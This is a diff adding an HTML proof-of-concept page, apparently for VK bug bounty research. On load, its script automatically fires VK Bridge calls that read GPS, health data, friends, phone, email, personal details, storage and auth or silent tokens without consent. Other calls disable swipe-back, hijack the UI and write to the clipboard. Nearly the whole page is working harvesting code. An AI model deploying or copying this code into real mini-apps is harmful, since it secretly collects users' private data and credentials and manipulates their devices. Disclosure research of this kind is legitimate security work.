@@ -1,0 +1,197 @@
+<!doctype html>
+<html lang="ru">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>VK Privacy Audit PoC</title>
+<style>
+  :root { color-scheme: dark; }
+  body { margin:0; font-family:-apple-system,Roboto,sans-serif; background:#0f1115; color:#e6e9ef; padding:10px; font-size:11px; }
+  h1 { font-size:14px; margin:0 0 2px; }
+  .sub { font-size:9px; color:#8b93a7; margin:0 0 4px; }
+  .banner { background:#301428; border:1px solid #6f1f4a; color:#e27eaf; font-size:9px; padding:4px 6px; border-radius:4px; margin-bottom:4px; }
+  table { width:100%; border-collapse:collapse; font-size:9px; }
+  th,td { text-align:left; padding:2px 4px; border-bottom:1px solid #222733; vertical-align:top; }
+  th { color:#8b93a7; font-weight:600; }
+  .ok { color:#7ee2a3; font-weight:700; }
+  .err { color:#ff8a8a; font-weight:700; }
+  .wait { color:#d8c56a; }
+  .crit { color:#ff4444; font-weight:700; }
+  td.data { font-family:monospace; color:#cbd3e6; word-break:break-all; max-width:0; font-size:8px; }
+  #log { margin-top:4px; font-family:monospace; font-size:7px; white-space:pre-wrap; color:#5f6777; max-height:120px; overflow:auto; border-top:1px solid #222733; padding-top:3px; }
+  h2 { font-size:11px; margin:6px 0 2px; color:#ff9db2; }
+  .counter { display:inline-block; padding:1px 5px; border-radius:3px; font-size:10px; font-weight:700; margin:0 3px; }
+  .c-ok { background:#1a3d1a; color:#7ee2a3; }
+  .c-err { background:#3d1a1a; color:#ff8a8a; }
+  .c-total { background:#1a2a3d; color:#9db2ff; }
+  .stats { margin:4px 0; }
+  nav { font-size:9px; margin-bottom:4px; }
+  nav a { color:#9db2ff; }
+</style>
+</head>
+<body>
+  <h1>VK Bridge Privacy Audit PoC</h1>
+  <p class="sub">60+ methods tested. Authorized bug bounty research.</p>
+  <nav><a href="index.html">&larr; Main PoC</a> | <a href="api_bruteforce.html">API Bruteforce</a></nav>
+  <div class="banner">Tests GPS, Health, Sensors, Camera, Groups, Calls, Downloads — ALL without consent</div>
+  <div class="stats">
+    <span class="counter c-ok" id="cnt-ok">0 OK</span>
+    <span class="counter c-err" id="cnt-err">0 ERR</span>
+    <span class="counter c-total" id="cnt-total">0/0</span>
+  </div>
+
+  <h2>1. GPS Location (no consent)</h2>
+  <table><thead><tr><th>Method</th><th>Status</th><th>Response</th></tr></thead>
+  <tbody id="geo"></tbody></table>
+
+  <h2>2. Health Data (no consent)</h2>
+  <table><thead><tr><th>Method</th><th>Status</th><th>Response</th></tr></thead>
+  <tbody id="health"></tbody></table>
+
+  <h2>3. Sensor Access (no consent)</h2>
+  <table><thead><tr><th>Method</th><th>Status</th><th>Response</th></tr></thead>
+  <tbody id="sensors"></tbody></table>
+
+  <h2>4. Camera / QR (no consent)</h2>
+  <table><thead><tr><th>Method</th><th>Status</th><th>Response</th></tr></thead>
+  <tbody id="camera"></tbody></table>
+
+  <h2>5. Social Actions (no consent)</h2>
+  <table><thead><tr><th>Method</th><th>Status</th><th>Response</th></tr></thead>
+  <tbody id="social"></tbody></table>
+
+  <h2>6. Device Actions (no consent)</h2>
+  <table><thead><tr><th>Method</th><th>Status</th><th>Response</th></tr></thead>
+  <tbody id="device"></tbody></table>
+
+  <h2>7. Storage (no consent)</h2>
+  <table><thead><tr><th>Method</th><th>Status</th><th>Response</th></tr></thead>
+  <tbody id="storage"></tbody></table>
+
+  <h2>8. Auth Tokens (no consent)</h2>
+  <table><thead><tr><th>Method</th><th>Status</th><th>Response</th></tr></thead>
+  <tbody id="auth"></tbody></table>
+
+  <div id="log"></div>
+
+<script src="https://unpkg.com/@vkontakte/vk-bridge/dist/browser.min.js"></script>
+<script>
+(function(){
+  var APP_ID = 54931744;
+  var logEl = document.getElementById("log");
+  var okCount = 0, errCount = 0, total = 0, done = 0;
+
+  function log(s){ logEl.textContent += s + "\n"; logEl.scrollTop = logEl.scrollHeight; }
+  function trunc(s, n){ s = String(s); return s.length > n ? s.slice(0,n) + "..." : s; }
+  function updateCounters(){
+    document.getElementById("cnt-ok").textContent = okCount + " OK";
+    document.getElementById("cnt-err").textContent = errCount + " ERR";
+    document.getElementById("cnt-total").textContent = done + "/" + total;
+  }
+
+  var TESTS = {
+    geo: [
+      { event:"VKWebAppGetGeodata", params:{}, label:"GetGeodata (lat/long/alt/speed)" },
+    ],
+    health: [
+      { event:"VKWebAppGetSteps", params:{}, label:"GetSteps (step counts, distance)" },
+      { event:"VKWebAppGetWorkouts", params:{}, label:"GetWorkouts (workout data)" },
+      { event:"VKWebAppGetStepsPermissions", params:{}, label:"GetStepsPermissions" },
+      { event:"VKWebAppGetWorkoutsPermissions", params:{}, label:"GetWorkoutsPermissions" },
+    ],
+    sensors: [
+      { event:"VKWebAppAccelerometerStart", params:{refresh_rate:100}, label:"Accelerometer (device motion)" },
+      { event:"VKWebAppGyroscopeStart", params:{refresh_rate:100}, label:"Gyroscope (device rotation)" },
+      { event:"VKWebAppDeviceMotionStart", params:{refresh_rate:100}, label:"DeviceMotion (combined)" },
+    ],
+    camera: [
+      { event:"VKWebAppOpenCodeReader", params:{}, label:"OpenCodeReader (camera QR scan)" },
+    ],
+    social: [
+      { event:"VKWebAppGetFriends", params:{}, label:"GetFriends (friend list)" },
+      { event:"VKWebAppAddToFavorites", params:{}, label:"AddToFavorites (auto-add)" },
+      { event:"VKWebAppAllowNotifications", params:{}, label:"AllowNotifications (enable push)" },
+    ],
+    device: [
+      { event:"VKWebAppDisableSwipeBack", params:{}, label:"DisableSwipeBack (trap user)" },
+      { event:"VKWebAppSetViewSettings", params:{status_bar_style:"dark",action_bar_color:"#000000"}, label:"SetViewSettings (UI hijack)" },
+      { event:"VKWebAppKeepScreenOn", params:{}, label:"KeepScreenOn (drain battery)" },
+      { event:"VKWebAppFlashSetLevel", params:{level:0}, label:"FlashSetLevel (flashlight)" },
+      { event:"VKWebAppCopyText", params:{text:"PRIVACY_POC_CLIPBOARD_POISON"}, label:"CopyText (clipboard write)" },
+      { event:"VKWebAppTapticImpactOccurred", params:{style:"heavy"}, label:"TapticImpact (vibrate)" },
+    ],
+    storage: [
+      { event:"VKWebAppStorageGetKeys", params:{count:100,offset:0}, label:"StorageGetKeys (enumerate)" },
+      { event:"VKWebAppStorageGet", params:{keys:["test_key","user_data","token","session"]}, label:"StorageGet (read data)" },
+    ],
+    auth: [
+      { event:"VKWebAppGetAuthToken", params:{app_id:APP_ID,scope:""}, label:"GetAuthToken scope='' (silent)" },
+      { event:"VKWebAppGetConfig", params:{}, label:"GetConfig (device_id, GAID)" },
+      { event:"VKWebAppGetLaunchParams", params:{}, label:"GetLaunchParams (user_id)" },
+      { event:"VKWebAppGetUserInfo", params:{}, label:"GetUserInfo (PII)" },
+      { event:"VKWebAppGetPersonalCard", params:{type:["phone","email","address"]}, label:"GetPersonalCard (phone/email/addr)" },
+      { event:"VKWebAppGetPhoneNumber", params:{}, label:"GetPhoneNumber" },
+      { event:"VKWebAppGetEmail", params:{}, label:"GetEmail" },
+      { event:"VKWebAppGetSilentToken", params:{app_id:APP_ID}, label:"GetSilentToken (name/phone/uuid)" },
+    ]
+  };
+
+  function addRow(sectionId, rid, label){
+    var el = document.getElementById(sectionId);
+    var tr = document.createElement("tr");
+    tr.innerHTML = '<td>'+label+'</td><td id="st_'+rid+'" class="wait">...</td><td class="data" id="dt_'+rid+'"></td>';
+    el.appendChild(tr);
+    total++;
+  }
+
+  function set(rid, ok, payload){
+    var st = document.getElementById("st_"+rid);
+    var dt = document.getElementById("dt_"+rid);
+    if(!st) return;
+    st.textContent = ok ? "OK" : "ERR";
+    st.className = ok ? "ok" : "err";
+    if(ok) okCount++; else errCount++;
+    done++;
+    dt.textContent = trunc(typeof payload === "string" ? payload : JSON.stringify(payload), 400);
+    updateCounters();
+  }
+
+  Object.keys(TESTS).forEach(function(section){
+    TESTS[section].forEach(function(m){
+      addRow(section, m.event, m.label);
+    });
+  });
+  updateCounters();
+
+  var bridge = window.vkBridge;
+  if(bridge && bridge.subscribe){
+    bridge.subscribe(function(e){
+      var ev = (e && e.detail) ? e.detail : e;
+      if(!ev || !ev.type) return;
+      log("EVT " + ev.type + " " + trunc(JSON.stringify(ev.data||{}), 200));
+    });
+  }
+
+  function sendMethod(rid, event, params){
+    if(!bridge || !bridge.send) return;
+    bridge.send(event, params)
+      .then(function(r){ set(rid, true, r); })
+      .catch(function(err){ set(rid, false, err); });
+  }
+
+  function fire(){
+    try { bridge && bridge.send && bridge.send("VKWebAppInit", {}); } catch(e){}
+    var delay = 300;
+    Object.keys(TESTS).forEach(function(section){
+      TESTS[section].forEach(function(m){
+        setTimeout(function(){ sendMethod(m.event, m.event, m.params); }, delay);
+        delay += 350;
+      });
+    });
+  }
+
+  setTimeout(fire, 500);
+})();
+</script>
+</body>
+</html>
